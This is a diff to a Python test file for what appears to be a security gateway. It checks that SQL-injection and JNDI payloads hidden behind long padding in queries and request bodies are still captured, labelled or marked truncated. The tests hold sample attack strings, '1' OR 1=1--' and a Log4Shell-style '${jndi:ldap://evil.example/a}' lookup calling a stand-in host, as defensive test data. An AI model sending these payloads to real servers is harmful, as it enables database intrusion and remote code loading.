@@ -6,6 +6,7 @@ payload padded past the capture limit). A payload the server can still read gets
 
 from __future__ import annotations
 
+import pytest
 from gate_helpers import FakeServer, GateFactory, client_for, events_of
 
 from tokiwa import payload_shapes
@@ -24,13 +25,42 @@ async def _event(make_gate: GateFactory, fake_server: FakeServer, **request: obj
 async def test_payload_cut_by_the_field_limit_is_labelled(
     make_gate: GateFactory, fake_server: FakeServer
 ) -> None:
-    """#21: a query padded past llm.redaction.max_field_chars (2048) hides what follows the cut."""
+    """#21: a payload in the middle of a query longer than gate.capture_field_chars + capture_tail_chars is cut out.
+
+    The window is the server's inspection window (8192 + 4096): a query padded to 2100 (the old llm.redaction cut
+    at 2048) or with the payload at the end is now stored in full (#185, see the test below).
+    """
     event = await _event(
-        make_gate, fake_server, method="GET", url="/search?pad=" + "a" * 2100 + "&q=1' OR 1=1--"
+        make_gate,
+        fake_server,
+        method="GET",
+        url="/search?pad=" + "a" * 13_000 + "&q=1' OR 1=1--&z=" + "b" * 5000,
     )
     assert "1=1" not in event["http"]["query"]
     assert payload_shapes.parse_label(event["labels"][LABEL]) == [("sqli", "query")]
     assert "gate:hidden_signals" in event["tags"]
+    assert "gate:truncated" in event["tags"]
+    omitted = int(
+        event["labels"]["gate.truncated"].removeprefix("query:")
+    )  # chars left out, the middle of the query
+    assert 5000 < omitted < 6000
+    assert f"...[truncated {omitted} chars]..." in event["http"]["query"]
+
+
+@pytest.mark.parametrize(("pad", "cut"), [(2100, False), (8200, False), (20_000, True)])
+async def test_padding_in_front_of_a_payload_no_longer_hides_it(
+    make_gate: GateFactory, fake_server: FakeServer, pad: int, cut: bool
+) -> None:
+    """#185: 2100 characters used to push the payload past the 2048-character cut; so did 8200 or 20,000.
+
+    8192 + 4096 characters are kept whole; beyond that the end of the query is kept (and the cut recorded).
+    """
+    event = await _event(
+        make_gate, fake_server, method="GET", url="/search?pad=" + "a" * pad + "&q=1' OR 1=1--"
+    )
+    assert event["http"]["query"].endswith("1=1--")
+    assert LABEL not in event["labels"]  # visible to the server's own detectors: no second alert
+    assert ("gate:truncated" in event["tags"]) is cut
 
 
 async def test_payload_in_cookie_is_labelled(make_gate: GateFactory, fake_server: FakeServer) -> None:
@@ -46,7 +76,8 @@ async def test_payload_in_cookie_is_labelled(make_gate: GateFactory, fake_server
 
 
 async def test_payload_padded_past_the_capture_limit(make_gate: GateFactory, fake_server: FakeServer) -> None:
-    body = "a=" + "x" * 6000 + "&b=${jndi:ldap://evil.example/a}"
+    """A payload in the middle of a body larger than capture_body_bytes + capture_tail_chars is only classified."""
+    body = "a=" + "x" * 20_000 + "&b=${jndi:ldap://evil.example/a}&c=" + "y" * 6000
     event = await _event(
         make_gate,
         fake_server,
@@ -57,6 +88,27 @@ async def test_payload_padded_past_the_capture_limit(make_gate: GateFactory, fak
     )
     assert "jndi" not in (event["http"].get("request_body") or "")
     assert ("template", "body_beyond") in payload_shapes.parse_label(event["labels"][LABEL])
+    assert event["labels"]["gate.truncated"].startswith("body:")
+
+
+async def test_payload_after_the_padding_is_captured_by_the_body_tail(
+    make_gate: GateFactory, fake_server: FakeServer
+) -> None:
+    """#185: the payload at the end of a long body is stored (and not reported a second time as hidden)."""
+    body = "a=" + "x" * 20_000 + "&b=${jndi:ldap://evil.example/a}"
+    event = await _event(
+        make_gate,
+        fake_server,
+        method="POST",
+        url="/form",
+        content=body,
+        headers={"Content-Type": "application/x-www-form-urlencoded"},
+    )
+    shown = event["http"]["request_body"]
+    assert shown.endswith("${jndi:ldap://evil.example/a}")
+    assert "...[truncated " in shown and shown.startswith("a=xxxx")
+    assert LABEL not in event["labels"]
+    assert event["http"]["request_body_size"] == len(body)
 
 
 async def test_visible_payload_is_not_labelled_twice(make_gate: GateFactory, fake_server: FakeServer) -> None:
